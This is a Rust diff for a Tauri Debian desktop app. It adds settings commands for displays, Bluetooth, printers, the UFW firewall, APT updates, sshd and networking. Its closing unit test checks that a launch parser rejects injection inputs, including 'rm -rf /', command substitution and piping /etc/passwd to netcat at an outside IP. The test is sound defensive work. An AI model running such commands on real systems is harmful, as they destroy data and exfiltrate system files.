@@ -1,7 +1,12 @@
 mod disk_analyzer;
 mod fs_engine;
 mod linux_audio_studio;
+mod linux_bluetooth;
+mod linux_displays;
 mod linux_perf;
+mod linux_printers;
+mod linux_security;
+mod linux_system_settings;
 mod lock_screen;
 mod quick_controls;
 mod shell_hud;
@@ -22,10 +27,41 @@ use linux_audio_studio::{
     get_audio_studio_snapshot_linux, set_app_session_audio_linux, set_channel_balance_linux,
     set_mic_state_linux, write_eq_preset_linux, AudioStudioSnapshot,
 };
+use linux_bluetooth::{
+    bluetooth_device_action_linux, get_bluetooth_overview_linux, scan_bluetooth_devices_linux,
+    set_bluetooth_discoverable_linux, set_bluetooth_power_linux, BluetoothOverview,
+};
+use linux_displays::{
+    apply_display_layout_linux, apply_saved_display_layout_if_exists, confirm_display_layout_linux,
+    get_display_overview_linux, revert_display_layout_linux, set_night_light_linux,
+    set_output_brightness_linux, DisplayLayoutApply, DisplayOverview, DisplaySafetyState,
+};
 use linux_perf::{
     reset_xrandr_gamma_linux, set_display_refresh_rate_linux, ColorGradeParams,
     KeyboardBacklightConfig, LinuxPerfConfig, LinuxPerfState, LinuxPerfTelemetry, PerfScenario,
     TabLinkItem, ThermalPolicy,
+};
+use linux_printers::{
+    add_printer_linux, cancel_print_job_linux, discover_printers_linux,
+    get_printers_overview_linux, print_test_page_linux, remove_printer_linux,
+    set_default_printer_linux, DiscoveredPrinter, PrintersOverview,
+};
+use linux_security::{
+    add_ufw_rule_linux, change_linux_password_linux, check_apt_updates_linux,
+    delete_ufw_rule_linux, get_security_overview_linux, get_ufw_status_linux,
+    run_apt_security_upgrade_linux, set_sshd_enabled_linux, set_ufw_default_policies_linux,
+    set_ufw_enabled_linux, set_unattended_upgrades_linux, sync_ufw_privileged_linux,
+    AptUpdateSummary, SecurityOverview, UfwRuleRequest, UfwStatus,
+};
+use linux_system_settings::{
+    apply_input_settings_linux, get_default_apps_linux, get_gtk_theme_settings_linux,
+    get_input_settings_linux, get_network_advanced_linux, get_time_and_about_linux,
+    launch_ime_config_linux, list_autostart_entries_linux, open_fallback_tool_linux,
+    remove_autostart_entry_linux, save_gtk_theme_settings_linux, set_airplane_mode_linux,
+    set_connection_dns_linux, set_default_app_linux, set_hostname_linux, set_ntp_enabled_linux,
+    set_timezone_linux, toggle_autostart_entry_linux, toggle_nm_connection_linux, AutostartEntry,
+    DefaultAppsOverview, GtkThemeSettings, InputSettingsOverview, NetworkAdvancedOverview,
+    TimeAndSystemAbout,
 };
 use lock_screen::{
     get_lock_public_state_sync, get_system_idle_seconds_linux, load_lock_config_sync,
@@ -770,6 +806,412 @@ async fn cmd_quit_app(app: AppHandle) {
     app.exit(0);
 }
 
+// ================= STANDALONE DEBIAN SYSTEM SETTINGS (ZERO GNOME/KDE) =================
+
+// --- Multi-Monitor & XRandR Displays ---
+#[tauri::command]
+async fn cmd_displays_overview(
+    safety: State<'_, DisplaySafetyState>,
+) -> Result<DisplayOverview, String> {
+    let st = safety.inner().clone();
+    tokio::task::spawn_blocking(move || get_display_overview_linux(&st))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_displays_apply(
+    safety: State<'_, DisplaySafetyState>,
+    layout: DisplayLayoutApply,
+    persist_immediately: Option<bool>,
+) -> Result<DisplayOverview, String> {
+    let st = safety.inner().clone();
+    let persist = persist_immediately.unwrap_or(false);
+    tokio::task::spawn_blocking(move || apply_display_layout_linux(&st, layout, persist))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_displays_confirm(
+    safety: State<'_, DisplaySafetyState>,
+    layout: Option<DisplayLayoutApply>,
+) -> Result<String, String> {
+    let st = safety.inner().clone();
+    tokio::task::spawn_blocking(move || confirm_display_layout_linux(&st, layout))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_displays_revert(
+    safety: State<'_, DisplaySafetyState>,
+) -> Result<DisplayOverview, String> {
+    let st = safety.inner().clone();
+    tokio::task::spawn_blocking(move || revert_display_layout_linux(&st))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_displays_set_night_light(
+    safety: State<'_, DisplaySafetyState>,
+    enabled: bool,
+    kelvin: u32,
+) -> Result<(bool, u32), String> {
+    let st = safety.inner().clone();
+    tokio::task::spawn_blocking(move || set_night_light_linux(&st, enabled, kelvin))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_displays_set_brightness(
+    output_name: Option<String>,
+    percent: u32,
+) -> Result<u32, String> {
+    tokio::task::spawn_blocking(move || set_output_brightness_linux(output_name, percent))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+// --- Bluetooth (BlueZ) ---
+#[tauri::command]
+async fn cmd_bt_overview() -> Result<BluetoothOverview, String> {
+    tokio::task::spawn_blocking(get_bluetooth_overview_linux)
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_bt_set_power(on: bool) -> Result<BluetoothOverview, String> {
+    tokio::task::spawn_blocking(move || set_bluetooth_power_linux(on))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_bt_set_discoverable(on: bool) -> Result<BluetoothOverview, String> {
+    tokio::task::spawn_blocking(move || set_bluetooth_discoverable_linux(on))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_bt_scan(duration_secs: Option<u8>) -> Result<BluetoothOverview, String> {
+    let secs = duration_secs.unwrap_or(5);
+    tokio::task::spawn_blocking(move || scan_bluetooth_devices_linux(secs))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_bt_device_action(mac: String, action: String) -> Result<String, String> {
+    tokio::task::spawn_blocking(move || bluetooth_device_action_linux(mac, action))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+// --- Printers & CUPS / mDNS Auto-Discovery ---
+#[tauri::command]
+async fn cmd_printers_overview() -> Result<PrintersOverview, String> {
+    tokio::task::spawn_blocking(get_printers_overview_linux)
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_printers_discover() -> Result<Vec<DiscoveredPrinter>, String> {
+    tokio::task::spawn_blocking(discover_printers_linux)
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_printers_add(name: String, uri: String, driverless: bool) -> Result<String, String> {
+    tokio::task::spawn_blocking(move || add_printer_linux(name, uri, driverless))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_printers_remove(name: String) -> Result<String, String> {
+    tokio::task::spawn_blocking(move || remove_printer_linux(name))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_printers_set_default(name: String) -> Result<String, String> {
+    tokio::task::spawn_blocking(move || set_default_printer_linux(name))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_printers_test_page(name: String) -> Result<String, String> {
+    tokio::task::spawn_blocking(move || print_test_page_linux(name))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_printers_cancel_job(job_id: String) -> Result<String, String> {
+    tokio::task::spawn_blocking(move || cancel_print_job_linux(job_id))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+// --- Security, UFW Firewall (Inbound & Outbound), APT Patches & Privacy ---
+#[tauri::command]
+async fn cmd_sec_overview() -> Result<SecurityOverview, String> {
+    tokio::task::spawn_blocking(get_security_overview_linux)
+        .await
+        .map_err(|e| format!("Task join error: {}", e))
+}
+
+#[tauri::command]
+async fn cmd_sec_ufw_status() -> Result<UfwStatus, String> {
+    tokio::task::spawn_blocking(get_ufw_status_linux)
+        .await
+        .map_err(|e| format!("Task join error: {}", e))
+}
+
+#[tauri::command]
+async fn cmd_sec_ufw_sync_privileged() -> Result<UfwStatus, String> {
+    tokio::task::spawn_blocking(sync_ufw_privileged_linux)
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_sec_ufw_set_enabled(enabled: bool) -> Result<UfwStatus, String> {
+    tokio::task::spawn_blocking(move || set_ufw_enabled_linux(enabled))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_sec_ufw_set_defaults(incoming: String, outgoing: String) -> Result<UfwStatus, String> {
+    tokio::task::spawn_blocking(move || set_ufw_default_policies_linux(incoming, outgoing))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_sec_ufw_add_rule(req: UfwRuleRequest) -> Result<String, String> {
+    tokio::task::spawn_blocking(move || add_ufw_rule_linux(req))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_sec_ufw_delete_rule(rule_num: u32) -> Result<String, String> {
+    tokio::task::spawn_blocking(move || delete_ufw_rule_linux(rule_num))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_sec_check_updates() -> Result<AptUpdateSummary, String> {
+    tokio::task::spawn_blocking(check_apt_updates_linux)
+        .await
+        .map_err(|e| format!("Task join error: {}", e))
+}
+
+#[tauri::command]
+async fn cmd_sec_run_upgrade(security_only: bool) -> Result<String, String> {
+    tokio::task::spawn_blocking(move || run_apt_security_upgrade_linux(security_only))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_sec_set_unattended(enable: bool) -> Result<bool, String> {
+    tokio::task::spawn_blocking(move || set_unattended_upgrades_linux(enable))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_sec_set_sshd(enable: bool) -> Result<bool, String> {
+    tokio::task::spawn_blocking(move || set_sshd_enabled_linux(enable))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_sec_change_password(current_pwd: String, new_pwd: String) -> Result<String, String> {
+    tokio::task::spawn_blocking(move || change_linux_password_linux(current_pwd, new_pwd))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+// --- Network Advanced, Input/IME, GTK Theme, Default Apps, Autostart, Time & About ---
+#[tauri::command]
+async fn cmd_sys_network_advanced() -> Result<NetworkAdvancedOverview, String> {
+    tokio::task::spawn_blocking(get_network_advanced_linux)
+        .await
+        .map_err(|e| format!("Task join error: {}", e))
+}
+
+#[tauri::command]
+async fn cmd_sys_set_airplane_mode(enabled: bool) -> Result<bool, String> {
+    tokio::task::spawn_blocking(move || set_airplane_mode_linux(enabled))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_sys_toggle_nm_connection(name: String, up: bool) -> Result<String, String> {
+    tokio::task::spawn_blocking(move || toggle_nm_connection_linux(name, up))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_sys_set_dns(conn_name: String, dns_raw: String) -> Result<String, String> {
+    tokio::task::spawn_blocking(move || set_connection_dns_linux(conn_name, dns_raw))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_sys_get_input() -> Result<InputSettingsOverview, String> {
+    tokio::task::spawn_blocking(get_input_settings_linux)
+        .await
+        .map_err(|e| format!("Task join error: {}", e))
+}
+
+#[tauri::command]
+async fn cmd_sys_apply_input(
+    tap_to_click: bool,
+    natural_scrolling: bool,
+    disable_while_typing: bool,
+    pointer_speed: f64,
+    keyboard_layout: String,
+    repeat_delay_ms: u32,
+    repeat_rate: u32,
+) -> Result<InputSettingsOverview, String> {
+    tokio::task::spawn_blocking(move || {
+        apply_input_settings_linux(
+            tap_to_click,
+            natural_scrolling,
+            disable_while_typing,
+            pointer_speed,
+            keyboard_layout,
+            repeat_delay_ms,
+            repeat_rate,
+        )
+    })
+    .await
+    .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_sys_launch_ime_config() -> Result<String, String> {
+    tokio::task::spawn_blocking(launch_ime_config_linux)
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_sys_get_gtk_theme() -> Result<GtkThemeSettings, String> {
+    tokio::task::spawn_blocking(get_gtk_theme_settings_linux)
+        .await
+        .map_err(|e| format!("Task join error: {}", e))
+}
+
+#[tauri::command]
+async fn cmd_sys_save_gtk_theme(
+    prefer_dark: bool,
+    theme_name: String,
+    icon_theme: String,
+    cursor_theme: String,
+) -> Result<GtkThemeSettings, String> {
+    tokio::task::spawn_blocking(move || {
+        save_gtk_theme_settings_linux(prefer_dark, theme_name, icon_theme, cursor_theme)
+    })
+    .await
+    .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_sys_get_default_apps() -> Result<DefaultAppsOverview, String> {
+    tokio::task::spawn_blocking(get_default_apps_linux)
+        .await
+        .map_err(|e| format!("Task join error: {}", e))
+}
+
+#[tauri::command]
+async fn cmd_sys_set_default_app(
+    role: String,
+    desktop_id: String,
+) -> Result<DefaultAppsOverview, String> {
+    tokio::task::spawn_blocking(move || set_default_app_linux(role, desktop_id))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_sys_list_autostart() -> Result<Vec<AutostartEntry>, String> {
+    tokio::task::spawn_blocking(list_autostart_entries_linux)
+        .await
+        .map_err(|e| format!("Task join error: {}", e))
+}
+
+#[tauri::command]
+async fn cmd_sys_toggle_autostart(
+    file_name: String,
+    enabled: bool,
+) -> Result<Vec<AutostartEntry>, String> {
+    tokio::task::spawn_blocking(move || toggle_autostart_entry_linux(file_name, enabled))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_sys_remove_autostart(file_name: String) -> Result<Vec<AutostartEntry>, String> {
+    tokio::task::spawn_blocking(move || remove_autostart_entry_linux(file_name))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_sys_time_about() -> Result<TimeAndSystemAbout, String> {
+    tokio::task::spawn_blocking(get_time_and_about_linux)
+        .await
+        .map_err(|e| format!("Task join error: {}", e))
+}
+
+#[tauri::command]
+async fn cmd_sys_set_ntp(enabled: bool) -> Result<bool, String> {
+    tokio::task::spawn_blocking(move || set_ntp_enabled_linux(enabled))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_sys_set_timezone(tz: String) -> Result<String, String> {
+    tokio::task::spawn_blocking(move || set_timezone_linux(tz))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_sys_set_hostname(host: String) -> Result<String, String> {
+    tokio::task::spawn_blocking(move || set_hostname_linux(host))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
+#[tauri::command]
+async fn cmd_sys_open_fallback_tool(tool_key: String) -> Result<String, String> {
+    tokio::task::spawn_blocking(move || open_fallback_tool_linux(tool_key))
+        .await
+        .map_err(|e| format!("Task join error: {}", e))?
+}
+
 #[cfg_attr(mobile, tauri::mobile_entry_point)]
 pub fn run() {
     let is_startup_mode = std::env::args().any(|a| a == "--startup");
@@ -785,9 +1227,13 @@ pub fn run() {
         .manage(ScanCancelState::new())
         .manage(BackdropState::new())
         .manage(LockIdleState::new())
+        .manage(DisplaySafetyState::new())
         .manage(perf_state)
         .setup(move |app| {
             perf_for_setup.spawn_background_loops();
+            if is_startup_mode {
+                let _ = apply_saved_display_layout_if_exists();
+            }
             if let Some(main_win) = app.get_webview_window("main") {
                 let app_handle = app.handle().clone();
                 let main_clone = main_win.clone();
@@ -961,6 +1407,21 @@ pub fn run() {
                 },
             );
 
+            let h_set = app.handle().clone();
+            let _ = app.global_shortcut().on_shortcut(
+                Shortcut::new(Some(Modifiers::CONTROL | Modifiers::SHIFT), Code::KeyI),
+                move |_a, _s, ev| {
+                    if ev.state() == ShortcutState::Pressed {
+                        let h = h_set.clone();
+                        tauri::async_runtime::spawn(async move {
+                            if !is_lock_curtain_visible(&h) {
+                                let _ = focus_main_and_switch(&h, "settings".into());
+                            }
+                        });
+                    }
+                },
+            );
+
             // Global Scenarios hotkeys: Ctrl+Alt+1..5
             let scenario_keys = [
                 (Code::Digit1, "gaming"),
@@ -1083,6 +1544,55 @@ pub fn run() {
             cmd_system_power,
             cmd_launch_target,
             cmd_quit_app,
+            cmd_displays_overview,
+            cmd_displays_apply,
+            cmd_displays_confirm,
+            cmd_displays_revert,
+            cmd_displays_set_night_light,
+            cmd_displays_set_brightness,
+            cmd_bt_overview,
+            cmd_bt_set_power,
+            cmd_bt_set_discoverable,
+            cmd_bt_scan,
+            cmd_bt_device_action,
+            cmd_printers_overview,
+            cmd_printers_discover,
+            cmd_printers_add,
+            cmd_printers_remove,
+            cmd_printers_set_default,
+            cmd_printers_test_page,
+            cmd_printers_cancel_job,
+            cmd_sec_overview,
+            cmd_sec_ufw_status,
+            cmd_sec_ufw_sync_privileged,
+            cmd_sec_ufw_set_enabled,
+            cmd_sec_ufw_set_defaults,
+            cmd_sec_ufw_add_rule,
+            cmd_sec_ufw_delete_rule,
+            cmd_sec_check_updates,
+            cmd_sec_run_upgrade,
+            cmd_sec_set_unattended,
+            cmd_sec_set_sshd,
+            cmd_sec_change_password,
+            cmd_sys_network_advanced,
+            cmd_sys_set_airplane_mode,
+            cmd_sys_toggle_nm_connection,
+            cmd_sys_set_dns,
+            cmd_sys_get_input,
+            cmd_sys_apply_input,
+            cmd_sys_launch_ime_config,
+            cmd_sys_get_gtk_theme,
+            cmd_sys_save_gtk_theme,
+            cmd_sys_get_default_apps,
+            cmd_sys_set_default_app,
+            cmd_sys_list_autostart,
+            cmd_sys_toggle_autostart,
+            cmd_sys_remove_autostart,
+            cmd_sys_time_about,
+            cmd_sys_set_ntp,
+            cmd_sys_set_timezone,
+            cmd_sys_set_hostname,
+            cmd_sys_open_fallback_tool,
         ])
         .build(tauri::generate_context!())
         .expect("error while building Aether Debian")
@@ -1158,5 +1668,32 @@ mod tests {
         let _studio = get_audio_studio_snapshot_linux().expect("audio studio");
         let _wifi = get_wifi_overview_sync(false);
         let _clean = scan_safe_temp_clean_sync();
+
+        // Standalone System Settings & Security Hardening checks
+        let disp_state = DisplaySafetyState::new();
+        let _disp = get_display_overview_linux(&disp_state).expect("display overview");
+        let _bt = get_bluetooth_overview_linux().expect("bluetooth overview");
+        let _printers = get_printers_overview_linux().expect("printers overview");
+        let sec = get_security_overview_linux();
+        assert!(sec.score <= 100);
+        assert!(matches!(
+            sec.ufw.default_incoming.as_str(),
+            "deny" | "reject" | "allow"
+        ));
+        let about = get_time_and_about_linux();
+        assert!(!about.os_name.is_empty());
+        assert!(!about.common_timezones.is_empty());
+        let _gtk = get_gtk_theme_settings_linux();
+        let _defs = get_default_apps_linux();
+        let _auto = list_autostart_entries_linux();
+
+        // Shell-injection hardening check on launch_target parser
+        assert_eq!(
+            shell_hud::parse_safe_exec_argv("firefox-esr --new-tab %u").unwrap(),
+            vec!["firefox-esr", "--new-tab"]
+        );
+        assert!(shell_hud::parse_safe_exec_argv("firefox; rm -rf /").is_err());
+        assert!(shell_hud::parse_safe_exec_argv("echo $(whoami)").is_err());
+        assert!(shell_hud::parse_safe_exec_argv("cat /etc/passwd | nc 1.2.3.4 99").is_err());
     }
 }
